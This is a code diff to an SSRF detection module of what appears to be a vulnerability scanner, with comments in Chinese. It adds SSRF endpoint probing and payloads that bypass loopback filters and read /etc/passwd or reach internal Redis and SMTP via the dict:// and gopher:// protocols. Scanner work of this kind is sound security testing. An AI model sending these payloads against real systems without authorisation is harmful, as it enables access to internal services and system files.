@@ -21,9 +21,28 @@ class SSRFPOC(BasePOC):
         "view", "dir", "show", "navigation", "open", "file_include",
     ]
 
+    # 常见易受SSRF攻击的端点（端点级探测）
+    SSRF_ENDPOINTS = [
+        "/fetch", "/api/fetch", "/proxy", "/api/proxy",
+        "/preview", "/api/preview", "/read", "/api/read",
+        "/import", "/api/import", "/export", "/api/export",
+        "/webhook", "/api/webhook", "/callback", "/api/callback",
+    ]
+
     # (payload, 协议级独有指纹列表, 描述)
     # 指纹必须是协议握手/响应特有字符串，不可能出现在普通HTML页面中
     PAYLOADS = [
+        # 127.0.0.1 绕过变体（十六进制、十进制、DNS 解析等）
+        ("http://0x7f000001", ["SSH-2.0", "redis_version"], "十六进制IP绕过(0x7f000001)"),
+        ("http://2130706433", ["SSH-2.0", "redis_version"], "十进制IP绕过(2130706433)"),
+        ("http://127.1", ["SSH-2.0", "redis_version"], "省略格式IP绕过(127.1)"),
+        ("http://[::1]", ["SSH-2.0", "redis_version"], "IPv6回环绕过([::1])"),
+        ("http://0.0.0.0", ["SSH-2.0", "redis_version"], "0.0.0.0绕过"),
+        ("http://127.0.0.1.nip.io", ["SSH-2.0", "redis_version"], "DNS解析绕过(nip.io)"),
+        ("http://localtest.me", ["SSH-2.0", "redis_version"], "DNS解析绕过(localtest.me)"),
+        ("file:///etc/passwd", ["root:x:0:0", "root:$"], "file协议读取/etc/passwd"),
+        ("dict://127.0.0.1:6379/info", ["redis_version", "connected_clients"], "DICT协议Redis"),
+        ("gopher://127.0.0.1:25/_", ["220 ", "SMTP"], "Gopher协议SMTP"),
         # SSH协议指纹（HTTP请求到22端口，SSH会返回协议头）
         ("http://127.0.0.1:22", ["SSH-2.0", "SSH-1.99"], "SSH服务探测(22端口)"),
         ("http://localhost:22", ["SSH-2.0", "SSH-1.99"], "SSH服务探测localhost"),
@@ -126,6 +145,38 @@ class SSRFPOC(BasePOC):
                                      "对内网IP段进行访问控制；禁止URL参数指向内网地址"
                         ))
                         return True
+
+        # ========== 端点级 SSRF 探测 ==========
+        for endpoint in self.SSRF_ENDPOINTS:
+            test_url = self._build_url(endpoint)
+            try:
+                resp = await self.http.get(test_url)
+                if not resp or resp.get("status", 0) == 404:
+                    continue
+                # 端点存在，用前几个 payload 测试
+                for payload, fingerprints, desc in all_payloads[:8]:
+                    param_url = f"{test_url}?url={urllib.parse.quote(payload)}"
+                    try:
+                        resp2 = await self.http.get(param_url, timeout=5)
+                        if not resp2:
+                            continue
+                        text = resp2.get("text", "")
+                        matched = [fp for fp in fingerprints
+                                   if len(fp) >= 3 and fp.lower() in text.lower()
+                                   and fp.lower() not in base_text.lower()]
+                        if len(matched) >= self.MIN_FINGERPRINT_MATCH:
+                            self.logger.add_result(ScanResult(
+                                module="漏洞扫描", name=self.name, severity=self.severity,
+                                target=param_url,
+                                detail=f"端点 {endpoint} 存在SSRF漏洞 ({desc})",
+                                evidence=f"Payload: {payload}\n响应包含协议指纹: {', '.join(matched[:5])}",
+                                solution="严格校验用户传入的URL，使用白名单限制可访问的协议和域名"
+                            ))
+                            return True
+                    except Exception:
+                        continue
+            except Exception:
+                continue
 
         # ========== OOB 盲 SSRF 检测 ==========
         if self.http.oob:
